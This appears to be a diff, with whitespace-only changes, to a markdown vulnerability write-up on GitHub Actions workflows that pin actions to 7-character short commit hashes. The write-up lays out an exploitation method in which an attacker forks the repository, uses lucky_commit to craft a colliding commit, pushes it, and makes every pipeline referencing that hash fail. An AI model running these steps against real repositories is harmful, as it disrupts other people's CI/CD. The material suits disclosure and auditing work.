@@ -7,15 +7,19 @@ GitHub Actions workflow files that pin action dependencies using 7-character com
 ## Indicators of Vulnerability
 
 - Workflow files pin action dependencies with 7-character shorthashes:
+
   ```yaml
   # Vulnerable: abbreviated shorthash
   uses: example-org/example-action/cli@76ff57a
   ```
+
 - Platform resolves forks into parent repository's commit namespace (GitHub does this by design)
 - Tarball endpoint accepts abbreviated refs:
+
   ```
   GET /repos/example-org/example-action/tarball/76ff57a
   ```
+
 - Action is widely referenced — increases blast radius
 
 ## Exploitation Methodology
@@ -23,31 +27,37 @@ GitHub Actions workflow files that pin action dependencies using 7-character com
 1. **Identify target shorthash** from `uses:` directives in public workflow files. 7-character hex prefix (e.g., `76ff57a`) is collision target.
 
 2. **Clone referenced repository:**
+
    ```bash
    git clone https://github.com/example-org/example-action.git
    cd example-action
    ```
 
 3. **Craft colliding commit** with `lucky-commit`:
+
    ```bash
    cargo install lucky_commit
    lucky_commit 76ff57a   # ~2 minutes on modern laptop; modifies HEAD commit in place
    ```
 
 4. **Fork target repository** (no write access to original required):
+
    ```
    Fork: example-org/example-action → attacker-account/example-action
    ```
 
 5. **Push colliding commit** to fork:
+
    ```bash
    git push attacker-fork HEAD:refs/heads/collision-branch
    ```
 
 6. **Verify ambiguity:**
+
    ```
    GET https://api.github.com/repos/example-org/example-action/tarball/76ff57a
    ```
+
    Successful collision returns `404 Not Found` instead of `302 Found`.
 
 7. **All pipelines referencing shorthash now fail** — CI/CD cannot resolve dependency.
